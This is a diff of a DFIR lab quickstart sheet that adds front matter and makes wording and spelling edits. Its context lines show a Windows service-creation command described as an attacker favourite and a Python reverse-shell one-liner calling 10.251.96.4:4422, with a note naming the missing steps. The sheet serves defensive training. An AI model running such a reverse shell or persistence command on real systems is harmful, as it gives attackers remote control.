@@ -1,7 +1,14 @@
-# DFIR Lab: Quickstart Sheet
-This is a DFIR lab quickstart reference sheet. It’s not meant to be a complete guide or a full cheat sheet, but a practical launchpad if you want to jump straight into hands-on labs without getting bogged down in theory.
+---
+title: "DFIR Lab: Quickstart Sheet"
+date: 2025-12-02
+source: REF
+kind: lab
+summary: "A launchpad for getting straight into hands-on DFIR labs."
+---
 
-Use it to orient yourself quickly, then build your own version as you go-add commands, artifacts, and patterns you’ve actually used. Your personal notes will always beat any generic cheat sheet.
+This is a DFIR lab quickstart reference sheet. It's a practical launchpad rather than a complete guide if you want to jump straight into hands-on labs without getting bogged down in theory.
+
+Use it to orient yourself quickly, then build your own version as you go, adding commands, artefacts and patterns you've actually used.
 
 ---
 
@@ -124,7 +131,7 @@ Core commands:
     
 - Enum: `sc query type= service state= all`
     
-- Creation (attacker favorite):
+- Creation (attacker favourite):
     
 
 `sc create <name> binPath= "<exe>" start= auto`
@@ -354,7 +361,7 @@ If RSTs are from the **scanner**, you’re likely seeing a SYN (half-open) scan.
 
 `python -c 'import socket,subprocess,os; s = socket.socket(socket.AF_INET, socket.SOCK_STREAM); s.connect(("10.251.96.4", 4422)); os.dup2(s.fileno(), 0); os.dup2(s.fileno(), 1); os.dup2(... # truncated in lab notes '`
 
-> Note: the snippet is intentionally truncated - a classic reverse shell usually also duplicates to `2` and then spawns a shell, e.g. `subprocess.call(["/bin/sh","-i"])`.
+> Note: the snippet is intentionally truncated. A classic reverse shell usually also duplicates to `2` and then spawns a shell, e.g. `subprocess.call(["/bin/sh","-i"])`.
 
 **What each piece does (summary)**
 
